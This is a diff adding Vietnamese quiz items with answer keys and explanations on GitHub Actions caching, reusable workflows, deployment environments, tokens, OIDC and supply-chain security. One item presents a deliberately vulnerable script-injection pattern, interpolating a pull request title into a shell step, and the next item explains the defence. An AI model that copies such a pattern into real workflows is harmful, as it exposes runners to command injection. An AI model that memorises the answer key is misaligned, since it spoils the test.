+      "explanation": "Nhiều image lớn dùng `type=gha,mode=max` dễ vượt trần 10 GB và đẩy sạch dependency cache (npm/go) của các job khác. Dùng `scope=` cô lập key hoặc dùng `type=registry` lưu cache ngay trên GHCR/ECR sẽ ổn định hơn.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 64,
+      "difficulty": "basic",
+      "question": "Khi bạn đã khai báo `uses: actions/setup-node@v4` kèm tham số `with: { node-version: 20, cache: 'npm' }`, phát biểu nào sau đây đúng?",
+      "options": [
+        "Vẫn bắt buộc phải thêm một step `actions/cache` thủ công cho `~/.npm`",
+        "`setup-node` đã tích hợp sẵn cơ chế tự động tính `hashFiles('**/package-lock.json')` và lưu/khôi phục global npm cache mà không cần cấu hình `actions/cache` thủ công",
+        "Tham số `cache: 'npm'` sẽ cache toàn bộ thư mục `node_modules` thay vì global cache",
+        "Tham số `cache: 'npm'` chỉ hoạt động trên macOS runner"
+      ],
+      "answer": 1,
+      "explanation": "Các official setup actions (`setup-node`, `setup-python`, `setup-go`, `setup-java`) đã tích hợp sẵn logic caching chuẩn hóa dựa trên lockfile, giúp YAML ngắn gọn và ít lỗi hơn.",
+      "category": "Caching & Artifacts"
+    },
+    {
+      "id": 65,
+      "difficulty": "basic",
+      "question": "Trigger nào BẮT BUỘC phải khai báo trong một file workflow để nó có thể được gọi lại bởi workflow khác (Reusable Workflow)?",
+      "options": [
+        "`on: workflow_dispatch`",
+        "`on: workflow_run`",
+        "`on: workflow_call`",
+        "`on: reusable`"
+      ],
+      "answer": 2,
+      "explanation": "`on: workflow_call` đánh dấu file workflow là một Reusable Workflow (callee) và cho phép định nghĩa `inputs`, `secrets` và `outputs`.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 66,
+      "difficulty": "basic",
+      "question": "Trong Caller Workflow, một Reusable Workflow được gọi ở cấp độ nào của file YAML?",
+      "options": [
+        "Bên trong một step (`steps[].uses:`)",
+        "Ở cấp độ `on:` trigger",
+        "Bên trong khối `services:`",
+        "Ở cấp độ một job (`jobs.<job_id>.uses:`), và job đó KHÔNG được khai báo kèm `runs-on:` hay `steps:`"
+      ],
+      "answer": 3,
+      "explanation": "Reusable Workflow đại diện cho một hoặc nhiều jobs hoàn chỉnh nên phải gọi trực tiếp bằng `jobs.<id>.uses: owner/repo/.github/workflows/file.yml@ref`.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 67,
+      "difficulty": "intermediate",
+      "question": "Sự khác biệt kiến trúc chính giữa **Composite Action** và **Reusable Workflow** là gì?",
+      "options": [
+        "Composite Action chạy như một step bên trong job của caller (chia sẻ cùng runner & filesystem); Reusable Workflow chạy thành một hoặc nhiều job độc lập (có thể tự định nghĩa `runs-on`, `environment`, `secrets`, `permissions` riêng)",
+        "Composite Action chỉ chạy được trên Linux; Reusable Workflow chạy trên mọi OS",
+        "Composite Action không nhận được `inputs`; Reusable Workflow nhận được `inputs`",
+        "Reusable Workflow không thể dùng trong cùng một repository"
+      ],
+      "answer": 0,
+      "explanation": "Composite Action gom các bước lặp lại trong cùng một job/runner; còn Reusable Workflow đóng gói toàn bộ một hoặc nhiều jobs hoàn chỉnh với cấu hình runner, environment và secret isolation riêng.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 68,
+      "difficulty": "basic",
+      "question": "Ba loại Custom Actions chính thức mà GitHub Actions hỗ trợ xây dựng là gì?",
+      "options": [
+        "Python, Go và Shell",
+        "JavaScript (Node.js), Docker Container và Composite",
+        "Kubernetes, Terraform và Ansible",
+        "Webhook, GraphQL và REST"
+      ],
+      "answer": 1,
+      "explanation": "GitHub Actions hỗ trợ đúng 3 loại Custom Actions khai báo trong `action.yml`: `using: node20` (JavaScript), `using: docker` (Docker Container), và `using: composite` (Composite).",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 69,
+      "difficulty": "intermediate",
+      "question": "Loại Custom Action nào CHỈ có thể chạy trên Linux runner và sẽ báo lỗi nếu gọi từ `macos-15` hay `windows-2022` runner?",
+      "options": [
+        "JavaScript Action",
+        "Composite Action",
+        "Docker Container Action",
+        "Reusable Workflow"
+      ],
+      "answer": 2,
+      "explanation": "Docker Container Actions (`using: docker`) yêu cầu Linux Docker daemon trên runner, do đó GitHub Actions chỉ hỗ trợ chạy chúng trên Linux runners.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 70,
+      "difficulty": "intermediate",
+      "question": "File metadata bắt buộc phải có ở thư mục gốc của một Custom Action (để khai báo `name`, `inputs`, `outputs` và `runs`) có tên là gì?",
+      "options": [
+        "`workflow.yml`",
+        "`manifest.json`",
+        "`github-action.toml`",
+        "`action.yml` (hoặc `action.yaml`)"
+      ],
+      "answer": 3,
+      "explanation": "Mọi Custom Action đều phải có file `action.yml` hoặc `action.yaml` mô tả giao diện đầu vào/ra và cách thức thực thi (`runs.using`).",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 71,
+      "difficulty": "intermediate",
+      "question": "Khi viết một **Composite Action** trong `action.yml`, yêu cầu bắt buộc đối với mỗi step có dùng lệnh `run:` bên trong là gì?",
+      "options": [
+        "Phải khai báo tường minh thuộc tính `shell:` (ví dụ `shell: bash` hoặc `shell: pwsh`) cho từng `run:` step",
+        "Phải khai báo `runs-on:` bên trong mỗi step",
+        "Không được phép gọi `uses:` bên trong Composite Action",
+        "Mọi lệnh phải viết bằng JavaScript"
+      ],
+      "answer": 0,
+      "explanation": "Khác với workflow thông thường có shell mặc định theo OS, mọi `run:` step bên trong Composite Action bắt buộc phải chỉ định rõ `shell:` nếu không GitHub sẽ báo lỗi parse.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 72,
+      "difficulty": "intermediate",
+      "question": "Trong Caller Workflow gọi một Reusable Workflow cùng tổ chức, khai báo `secrets: inherit` có tác dụng gì?",
+      "options": [
+        "Sao chép toàn bộ secrets của callee về lưu vào repository caller",
+        "Tự động truyền toàn bộ các secrets mà caller đang có quyền truy cập vào Reusable Workflow mà không cần liệt kê thủ công từng secret một",
+        "Cho phép fork PR từ bên ngoài đọc được toàn bộ Organization Secrets",
+        "Tự động tạo mới `GITHUB_TOKEN` có quyền admin"
+      ],
+      "answer": 1,
+      "explanation": "`secrets: inherit` rút gọn cấu hình khi gọi Reusable Workflow nội bộ trong cùng repo hoặc cùng organization, tránh phải khai báo lặp lại hàng loạt secret mapping.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 73,
+      "difficulty": "advanced",
+      "question": "Giới hạn tối đa về độ sâu lồng nhau (nesting) và tổng số Reusable Workflows được phép gọi trong một workflow run duy nhất là bao nhiêu?",
+      "options": [
+        "Tối đa 2 cấp lồng nhau và tổng 10 workflows",
+        "Không giới hạn độ sâu lồng nhau",
+        "Tối đa 4 cấp workflow lồng nhau và tổng tối đa 50 reusable workflows trong một run",
+        "Chỉ được gọi 1 cấp (Reusable Workflow không thể gọi tiếp Reusable Workflow khác)"
+      ],
+      "answer": 2,
+      "explanation": "GitHub Actions cho phép lồng nhau tối đa 4 cấp (Caller → Callee 1 → Callee 2 → Callee 3 → Callee 4) với tổng cộng tối đa 50 reusable workflows trong cùng một workflow run.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 74,
+      "difficulty": "intermediate",
+      "question": "Tại sao các chuyên gia DevSecOps khuyến nghị ghim (pin) third-party actions bằng **full 40-character commit SHA** (ví dụ `uses: foo/bar@a1b2c3...`) thay vì tag phiên bản (`@v4`)?",
+      "options": [
+        "Vì GitHub sẽ ngừng hỗ trợ cú pháp `@v4` trong tương lai",
+        "Vì ghim bằng SHA giúp action tải nhanh hơn 10 lần",
+        "Vì tag `@v4` không hoạt động trên private repository",
+        "Vì Git tag có thể bị thay đổi (mutable) — nếu repo action bị chiếm quyền, kẻ tấn công có thể trỏ lại tag `@v4` sang commit chứa mã độc; còn commit SHA là bất biến (immutable)"
+      ],
+      "answer": 3,
+      "explanation": "Ghim bằng full commit SHA là biện pháp phòng thủ trọng yếu chống tấn công chuỗi cung ứng kiểu tag hijacking (như vụ tấn công `tj-actions/changed-files`).",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 75,
+      "difficulty": "intermediate",
+      "question": "Để Caller Workflow đọc được một giá trị trả về (như `docker_digest`) từ Reusable Workflow ở một job tiếp theo, Reusable Workflow phải ánh xạ dữ liệu qua cấu trúc nào?",
+      "options": [
+        "Khai báo `on.workflow_call.outputs.<name>.value: ${{ jobs.<job_id>.outputs.<out> }}` (trong đó job nội bộ ánh xạ từ `steps.<id>.outputs.*`)",
+        "Ghi trực tiếp vào `$GITHUB_ENV` trong Reusable Workflow",
+        "Chỉ cần ghi vào `$GITHUB_OUTPUT` của step cuối cùng mà không cần khai báo ở cấp job hay `workflow_call`",
+        "Lưu vào file cục bộ trên ổ đĩa runner để caller đọc lại"
+      ],
+      "answer": 0,
+      "explanation": "Dữ liệu phải được truyền qua 3 tầng rõ ràng: Step (`$GITHUB_OUTPUT`) → Callee Job (`jobs.<id>.outputs`) → Callee Workflow (`on.workflow_call.outputs`), sau đó Caller đọc qua `${{ needs.<caller_job_id>.outputs.<name> }}`.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 76,
+      "difficulty": "advanced",
+      "question": "So với Docker Container Action, hai ưu điểm kỹ thuật nổi bật nhất của **JavaScript (Node.js) Action** là gì?",
+      "options": [
+        "Tự động cài đặt được mọi gói `apt` của Linux và chỉ chạy trên Ubuntu",
+        "Thời gian khởi chạy nhanh hơn rất nhiều (không phải pull/build Docker image) và hỗ trợ đa nền tảng trên cả Linux, macOS lẫn Windows runners",
+        "Không cần file `action.yml` và có quyền root mặc định",
+        "Có thể chạy song song nhiều jobs trong cùng một step"
+      ],
+      "answer": 1,
+      "explanation": "JavaScript Actions chạy trực tiếp trên Node runtime có sẵn của runner nên khởi chạy gần như tức thì và hoạt động xuyên suốt Linux, macOS và Windows.",
+      "category": "Reusability & Actions"
+    },
+    {
+      "id": 77,
+      "difficulty": "basic",
+      "question": "Tính năng **GitHub Environments** được sử dụng chủ yếu để giải quyết bài toán nào trong CD pipeline?",
+      "options": [
+        "Tạo môi trường ảo Python virtualenv trên runner",
+        "Quản lý nhiều phiên bản hệ điều hành Ubuntu trong `strategy.matrix`",
+        "Mô hình hóa các đích triển khai (`staging`, `production`) kèm Protection Rules, Secrets/Variables riêng biệt và theo dõi lịch sử Deployments",
+        "Thay thế hoàn toàn Kubernetes Namespaces"
+      ],
+      "answer": 2,
+      "explanation": "GitHub Environments giúp áp đặt quy trình phê duyệt, giới hạn nhánh deploy và tách biệt credentials giữa các môi trường dev/staging/production.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 78,
+      "difficulty": "basic",
+      "question": "Deployment Protection Rule nào trong GitHub Environment yêu cầu tối thiểu một thành viên hoặc team được chỉ định phải bấm phê duyệt thủ công trước khi job deploy được phép thực thi?",
+      "options": [
+        "Wait timer",
+        "Branch protection rule",
+        "CODEOWNERS gate",
+        "Required reviewers"
+      ],
+      "answer": 3,
+      "explanation": "Required reviewers (cho phép chỉ định tối đa 6 người dùng hoặc team) giữ job ở trạng thái Waiting cho đến khi một reviewer phê duyệt thủ công.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 79,
+      "difficulty": "basic",
+      "question": "Nếu cùng một tên biến/secret `API_ENDPOINT` được khai báo ở cả 3 cấp: Organization, Repository và Environment, giá trị ở cấp nào sẽ có độ ưu tiên cao nhất (ghi đè các cấp còn lại)?",
+      "options": [
+        "Environment > Repository > Organization",
+        "Organization > Repository > Environment",
+        "Repository > Environment > Organization",
+        "Workflow sẽ báo lỗi trùng tên và không thể chạy"
+      ],
+      "answer": 0,
+      "explanation": "Cấp cụ thể nhất luôn thắng: Environment secrets/vars ghi đè Repository secrets/vars, và Repository ghi đè Organization.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 80,
+      "difficulty": "intermediate",
+      "question": "Thuộc tính `environment.url` (ví dụ `url: ${{ steps.deploy.outputs.preview_url }}`) trong một job deployment có công dụng gì?",
+      "options": [
+        "Tự động đăng ký tên miền DNS mới trên Cloudflare",
+        "Hiển thị đường dẫn trực tiếp tới ứng dụng vừa triển khai ngay trên giao diện Workflow graph, trang Deployments và hộp kiểm tra của Pull Request",
+        "Gửi HTTP health check lặp lại 10 lần tới URL đó để kiểm tra downtime",
+        "Chặn mọi kết nối mạng từ runner ngoại trừ URL đó"
+      ],
+      "answer": 1,
+      "explanation": "`environment.url` cho phép gắn link động (như PR Preview URL hoặc Production URL) để QA/PM bấm xem ngay bản triển khai từ giao diện GitHub.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 81,
+      "difficulty": "intermediate",
+      "question": "Deployment Protection Rule **Wait timer** trong GitHub Environment có tác dụng gì?",
+      "options": [
+        "Giới hạn thời gian tối đa một job deploy được phép chạy trước khi timeout",
+        "Tự động chạy lại job deploy sau mỗi khoảng thời gian cố định",
+        "Tạm dừng việc khởi chạy job deploy trong một khoảng thời gian cấu hình (1 đến 43.200 phút) trước khi thực thi, tạo khoảng đệm quan sát hoặc hủy deploy",
+        "Chờ cho đến khi tất cả các Pull Request trong repository được merge hết"
+      ],
+      "answer": 2,
+      "explanation": "Wait timer trì hoãn việc bắt đầu job deploy trong một số phút định sẵn (ví dụ 15 phút soak time sau khi deploy staging trước khi tự động đẩy lên production).",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 82,
+      "difficulty": "intermediate",
+      "question": "Tại sao việc bật chính sách **Deployment branches and tags** (chỉ cho phép nhánh `main` hoặc tag `v*`) trên Environment `production` lại tối quan trọng về mặt bảo mật?",
+      "options": [
+        "Để tăng tốc độ clone Git repository khi deploy",
+        "Để tự động xóa các nhánh feature sau khi deploy xong",
+        "Để giảm số lượng phút chạy GitHub Actions bị tính phí",
+        "Để ngăn chặn bất kỳ ai mở một nhánh tính năng chứa workflow sửa đổi trỏ vào `environment: production` nhằm đánh cắp Production Secrets hoặc deploy code chưa qua review"
+      ],
+      "answer": 3,
+      "explanation": "Nếu không giới hạn Deployment Branches, bất kỳ developer nào có quyền push nhánh mới đều có thể sửa YAML để in/trích xuất Production Environment Secrets ngay từ nhánh feature chưa được merge.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 83,
+      "difficulty": "basic",
+      "question": "Địa chỉ hostname registry chính thức của **GitHub Container Registry (GHCR)** là gì?",
+      "options": [
+        "`ghcr.io`",
+        "`registry.github.com`",
+        "`docker.github.io`",
+        "`containers.github.com`"
+      ],
+      "answer": 0,
+      "explanation": "GitHub Container Registry sử dụng domain `ghcr.io` (ví dụ `ghcr.io/owner/image:tag`).",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 84,
+      "difficulty": "intermediate",
+      "question": "Để một job sử dụng `GITHUB_TOKEN` có thể push Docker image mới lên **GHCR (`ghcr.io`)**, quyền tối thiểu nào phải được khai báo trong khối `permissions:`?",
+      "options": [
+        "`contents: write`",
+        "`packages: write`",
+        "`deployments: write`",
+        "`actions: write`"
+      ],
+      "answer": 1,
+      "explanation": "GHCR thuộc hệ thống GitHub Packages, nên `GITHUB_TOKEN` cần quyền `packages: write` để đẩy container image lên `ghcr.io`.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 85,
+      "difficulty": "intermediate",
+      "question": "Trong pipeline build & publish Docker image, action `docker/metadata-action` thường đặt ngay trước `docker/build-push-action` để làm gì?",
+      "options": [
+        "Quét lỗ hổng CVE bên trong Docker image",
+        "Tối ưu kích thước Dockerfile bằng cách gộp các lệnh `RUN`",
+        "Tự động trích xuất GitHub context (branch, tag SemVer, PR, commit SHA) để sinh danh sách Docker `tags` và OCI `labels` chuẩn hóa",
+        "Khởi chạy Docker Buildx daemon trên self-hosted runner"
+      ],
+      "answer": 2,
+      "explanation": "`docker/metadata-action` giúp tự động sinh tags chuẩn (như `1.2.3`, `1.2`, `sha-a1b2c3d`, `latest`) và gắn OCI annotations chuẩn (link repo, commit, license) mà không cần viết bash script phức tạp.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 86,
+      "difficulty": "intermediate",
+      "question": "Khi đăng nhập vào `ghcr.io` bên trong GitHub Actions bằng `docker/login-action@v3` mà không muốn tạo Personal Access Token (PAT), cặp `username` và `password` chuẩn nhất là gì?",
+      "options": [
+        "`username: root` và `password: ${{ vars.GHCR_KEY }}`",
+        "`username: ${{ github.repository }}` và `password: ${{ github.sha }}`",
+        "`username: oauth2` và `password: ${{ secrets.NPM_TOKEN }}`",
+        "`username: ${{ github.actor }}` và `password: ${{ secrets.GITHUB_TOKEN }}`"
+      ],
+      "answer": 3,
+      "explanation": "Dùng `${{ github.actor }}` làm username và `${{ secrets.GITHUB_TOKEN }}` (với `packages: write`) cho phép xác thực tự động, không cần quản lý hay xoay vòng PAT thủ công.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 87,
+      "difficulty": "advanced",
+      "question": "Một job có khai báo `environment: production` (được bảo vệ bởi Required Reviewers). Ở thời điểm job đang chờ phê duyệt, trạng thái của **Environment Secrets** và **Runner** ra sao?",
+      "options": [
+        "Job ở trạng thái Waiting, chưa được cấp phát runner và hoàn toàn CHƯA được truy cập Environment Secrets cho tới khi toàn bộ protection rules được phê duyệt thành công",
+        "Runner đã khởi động sẵn và nạp Environment Secrets vào bộ nhớ trong lúc chờ duyệt",
+        "Environment Secrets được inject ngay từ bước checkout nhưng job bị tạm dừng trước lệnh deploy",
+        "Required Reviewers chỉ chặn bước cuối cùng của job, các step đầu vẫn chạy bình thường"
+      ],
+      "answer": 0,
+      "explanation": "GitHub chỉ cấp phát runner và giải mã/inject Environment Secrets sau khi mọi Protection Rules (Required Reviewers, Wait Timer, Custom Rules) đều đã pass, đảm bảo không có rò rỉ trước khi phê duyệt.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 88,
+      "difficulty": "advanced",
+      "question": "Trong job tạo Release tự động bằng `semantic-release` hoặc `git describe --tags`, lệnh git thường báo lỗi không tìm thấy tag cũ dù repo có nhiều tags. Nguyên nhân và cách sửa với `actions/checkout@v4` là gì?",
+      "options": [
+        "Do `actions/checkout` không hỗ trợ Git tags; phải chạy `git clone` thủ công",
+        "Do `actions/checkout` mặc định thực hiện shallow clone với `fetch-depth: 1` (chỉ tải 1 commit duy nhất); cần đặt `with: fetch-depth: 0` để lấy toàn bộ lịch sử commit và tags",
+        "Do thiếu quyền `packages: read` trong `permissions:`",
+        "Do runner Ubuntu không có sẵn gói `git-lfs`"
+      ],
+      "answer": 1,
+      "explanation": "Mặc định `fetch-depth: 1` giúp CI clone cực nhanh, nhưng các công cụ cần đọc git log/tags để tính version hoặc sinh changelog bắt buộc phải cấu hình `fetch-depth: 0`.",
+      "category": "Deploy & Environments"
+    },
+    {
+      "id": 89,
+      "difficulty": "basic",
+      "question": "Phát biểu nào sau đây mô tả ĐÚNG về `GITHUB_TOKEN` trong GitHub Actions?",
+      "options": [
+        "Là một Personal Access Token vĩnh viễn gắn với tài khoản admin của repo",
+        "Phải do kỹ sư DevOps tự tạo thủ công và dán vào Repository Secrets trước khi chạy workflow",
+        "Là một installation access token ngắn hạn do GitHub tự động sinh ra cho mỗi workflow run và tự động hết hạn ngay khi job/workflow kết thúc",
+        "Có quyền đọc/ghi toàn bộ mọi repository trong cùng một GitHub Organization"
+      ],
+      "answer": 2,
+      "explanation": "`GITHUB_TOKEN` được GitHub cấp phát tự động cho từng run, phạm vi giới hạn trong chính repository hiện tại và tự động hết hiệu lực sau khi hoàn tất.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 90,
+      "difficulty": "basic",
+      "question": "Cách áp dụng nguyên tắc **Đặc quyền tối thiểu (Least Privilege)** tốt nhất cho `GITHUB_TOKEN` trong file workflow YAML là gì?",
+      "options": [
+        "Đặt `permissions: write-all` ở đầu workflow để tránh lỗi thiếu quyền",
+        "Không khai báo khối `permissions:` để luôn dùng quyền mặc định của organization",
+        "Thay thế `GITHUB_TOKEN` bằng Classic Personal Access Token có scope `repo`",
+        "Đặt `permissions: contents: read` (hoặc `permissions: {}`) ở cấp workflow và chỉ cấp thêm đúng quyền ghi cần thiết ở từng job cụ thể"
+      ],
+      "answer": 3,
+      "explanation": "Khai báo quyền tối thiểu ở cấp workflow (`contents: read` hoặc `{}`) rồi mở rộng chọn lọc ở đúng job cần dùng (như `packages: write`, `id-token: write`) giới hạn tối đa blast radius nếu một job bị xâm nhập.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 91,
+      "difficulty": "advanced",
+      "question": "Khi một job dùng `GITHUB_TOKEN` để tự động push commit hoặc mở một Pull Request mới, tại sao các workflow khác lắng nghe sự kiện `push`/`pull_request` mặc định KHÔNG được kích hoạt?",
+      "options": [
+        "Đây là cơ chế bảo vệ của GitHub nhằm ngăn chặn vòng lặp kích hoạt đệ quy vô hạn (infinite workflow loops); nếu thực sự cần kích hoạt workflow nối tiếp thì phải dùng GitHub App installation token hoặc PAT",
+        "Vì `GITHUB_TOKEN` không thể thực hiện lệnh `git push`",
+        "Vì GitHub bị lỗi webhook đối với các commit tự động",
+        "Vì chỉ có trigger `schedule` mới chạy sau commit của bot"
+      ],
+      "answer": 0,
+      "explanation": "GitHub cố tình chặn sự kiện sinh ra bởi `GITHUB_TOKEN` không trigger workflow mới (ngoại trừ `workflow_dispatch` và `repository_dispatch`) để tránh bot tự kích hoạt chính nó vô tận. Dùng GitHub App token là giải pháp khuyến nghị nếu cần trigger tiếp.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 92,
+      "difficulty": "basic",
+      "question": "Lợi ích bảo mật cốt lõi khi sử dụng **OIDC (OpenID Connect)** để xác thực từ GitHub Actions lên AWS, GCP hoặc Azure là gì?",
+      "options": [
+        "Tăng tốc độ băng thông mạng giữa GitHub Runner và Cloud Provider",
+        "Loại bỏ hoàn toàn các static long-lived cloud access keys trong GitHub Secrets bằng cách trao đổi short-lived JWT lấy temporary credentials có thời hạn ngắn",
+        "Tự động mã hóa toàn bộ cơ sở dữ liệu trên AWS RDS",
+        "Cho phép deploy lên AWS mà không cần tạo IAM Role"
+      ],
+      "answer": 1,
+      "explanation": "OIDC cho phép GitHub phát hành JWT ngắn hạn để Cloud IAM xác minh và cấp temporary credentials tự động hết hạn, loại bỏ rủi ro rò rỉ khóa tĩnh và gánh nặng xoay vòng key.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 93,
+      "difficulty": "basic",
+      "question": "Quyền `permissions:` nào BẮT BUỘC phải được khai báo ở job (hoặc workflow) để runner có thể yêu cầu OIDC JWT token từ GitHub nhằm đăng nhập vào AWS/GCP/Azure?",
+      "options": [
+        "`oidc: read`",
+        "`secrets: write`",
+        "`id-token: write`",
+        "`cloud-auth: write`"
+      ],
+      "answer": 2,
+      "explanation": "Khai báo `permissions: id-token: write` là điều kiện bắt buộc để các action như `aws-actions/configure-aws-credentials` hay `google-github-actions/auth` lấy được OIDC JWT từ GitHub.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 94,
+      "difficulty": "advanced",
+      "question": "Khi thiết lập **AWS IAM Trust Policy** cho GitHub OIDC Provider, lỗi cấu hình nguy hiểm phổ biến nhất liên quan đến claim `sub` (`token.actions.githubusercontent.com:sub`) là gì?",
+      "options": [
+        "Không chỉ định `aws-region` bên trong Trust Policy",
+        "Đặt thời hạn session ngắn hơn 15 phút",
+        "Dùng `StringEquals` thay vì `StringLike` cho một nhánh cố định",
+        "Quên kiểm tra claim `sub` hoặc đặt wildcard quá rộng (như `repo:*/*` hay `repo:my-org/*`) khiến bất kỳ repository/nhánh không được phép nào cũng có thể assume IAM Role production"
+      ],
+      "answer": 3,
+      "explanation": "Nếu thiếu điều kiện `sub` hoặc dùng wildcard quá rộng, bất kỳ repo nào (thậm chí repo của người khác trên toàn GitHub nếu quên org) đều có thể đổi OIDC JWT để assume AWS Role của bạn. Luôn khóa chặt tới đúng `repo:org/name:environment:production` hoặc `ref:refs/heads/main`.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 95,
+      "difficulty": "intermediate",
+      "question": "Đoạn YAML nào sau đây chứa lỗ hổng bảo mật **Script Injection** nghiêm trọng?",
+      "options": [
+        "`run: echo \"New PR: ${{ github.event.pull_request.title }}\"`",
+        "`env: { PR_TITLE: '${{ github.event.pull_request.title }}' }` kết hợp `run: echo \"New PR: $PR_TITLE\"`",
+        "`run: echo \"Commit SHA: ${{ github.sha }}\"`",
+        "`run: echo \"Workflow: ${{ github.workflow }}\"`"
+      ],
+      "answer": 0,
+      "explanation": "`github.event.pull_request.title` là dữ liệu người dùng bên ngoài có thể tùy ý kiểm soát. Nội suy trực tiếp `${{ ... }}` vào `run:` cho phép kẻ tấn công chèn ký tự `\"` và câu lệnh shell độc hại thực thi thẳng trên runner.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 96,
+      "difficulty": "intermediate",
+      "question": "Cách phòng chống triệt để lỗ hổng **Script Injection** khi cần xử lý dữ liệu không tin cậy (như `github.event.issue.body`, `github.head_ref`, `github.event.comment.body`) trong một step `run:` là gì?",
+      "options": [
+        "Bọc biểu thức `${{ ... }}` trong dấu ngoặc đơn bên trong câu lệnh `run:`",
+        "Gán biểu thức `${{ ... }}` vào một biến môi trường trong khối `env:` của step, sau đó tham chiếu bằng biến shell đã đặt trong ngoặc kép (ví dụ `\"$ISSUE_BODY\"`) bên trong `run:`",
+        "Đổi shell mặc định từ `bash` sang `sh`",
+        "Đặt `continue-on-error: true` cho step đó"
+      ],
+      "answer": 1,
+      "explanation": "Khi đưa vào khối `env:`, giá trị được truyền qua biến môi trường của tiến trình hệ điều hành nên shell không bao giờ phân tích nội dung đó thành mã lệnh thực thi (kể cả khi chứa `;`, `$(...)`, backtick hay dấu ngoặc kép).",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 97,
+      "difficulty": "basic",
+      "question": "Việc thêm mục `package-ecosystem: \"github-actions\"` vào file `.github/dependabot.yml` mang lại lợi ích nào cho dự án?",
+      "options": [
+        "Tự động cài đặt GitHub Actions runner trên máy cục bộ",
+        "Tự động tối ưu thời gian chạy các job song song",
+        "Dependabot tự động theo dõi và mở Pull Request cập nhật phiên bản/commit SHA mới nhất cho toàn bộ các actions đang dùng trong `.github/workflows/`",
+        "Tự động chạy unit test mỗi khi có PR mới"
+      ],
+      "answer": 2,
+      "explanation": "Dependabot hỗ trợ hệ sinh thái `github-actions`, giúp giữ các third-party actions luôn cập nhật bản vá bảo mật mới nhất — đặc biệt cực kỳ hữu ích khi bạn đang áp dụng SHA pinning.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 98,
+      "difficulty": "intermediate",
+      "question": "Khi tích hợp **CodeQL** (hoặc các công cụ quét bảo mật như Trivy, Semgrep) để upload báo cáo lỗ hổng định dạng **SARIF** lên tab GitHub Security (Code Scanning), job cần được cấp quyền `permissions:` nào?",
+      "options": [
+        "`issues: write`",
+        "`checks: write`",
+        "`deployments: write`",
+        "`security-events: write`"
+      ],
+      "answer": 3,
+      "explanation": "Action `github/codeql-action/upload-sarif` (và `codeql-action/analyze`) yêu cầu quyền `security-events: write` để đẩy kết quả phân tích SARIF lên bảng điều khiển Code Scanning.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 99,
+      "difficulty": "advanced",
+      "question": "Action `actions/attest-build-provenance` (kết hợp chuẩn SLSA và quyền `attestations: write`, `id-token: write`) giải quyết bài toán bảo mật chuỗi cung ứng phần mềm nào?",
+      "options": [
+        "Tạo chứng thực mật mã (cryptographic build provenance attestation) gắn chặt với digest của binary/container image, giúp hệ thống deploy xác minh artifact đó thực sự được build từ đúng repository và workflow hợp lệ",
+        "Tự động mã hóa mã nguồn trước khi push lên GitHub",
+        "Thay thế hoàn toàn bước chạy unit test và integration test",
+        "Ngăn developer push trực tiếp lên nhánh `main`"
+      ],
+      "answer": 0,
+      "explanation": "Build Provenance Attestation ký bằng Sigstore/OIDC tạo ra bằng chứng mật mã không thể giả mạo về nguồn gốc của artifact/Docker image, cho phép admission controller (như Kyverno/Policy Controller) kiểm chứng trước khi chạy trên production.",
+      "category": "Security & OIDC"
+    },
+    {
+      "id": 100,
+      "difficulty": "advanced",
+      "question": "Trong một step lấy secret động tại runtime từ HashiCorp Vault hoặc AWS Secrets Manager (không khai báo sẵn trong GitHub Secrets), lệnh workflow command nào giúp ngăn giá trị secret đó bị in lộ ra log của các step phía sau?",
+      "options": [
+        "`echo \"::hide-secret::$DYNAMIC_TOKEN\"`",
+        "`echo \"::add-mask::$DYNAMIC_TOKEN\"`",
+        "`echo \"$DYNAMIC_TOKEN\" >> \"$GITHUB_SECRET\"`",
+        "`unset DYNAMIC_TOKEN && export MASK=1`"
+      ],
+      "answer": 1,
+      "explanation": "Lệnh `echo \"::add-mask::$VALUE\"` đăng ký chuỗi giá trị đó vào bộ lọc mask của runner; từ thời điểm đó trở đi, mọi lần xuất hiện của giá trị trong stdout/stderr sẽ tự động bị thay thế bằng `***`.",
+      "category": "Security & OIDC"
+    }
+  ]
+}
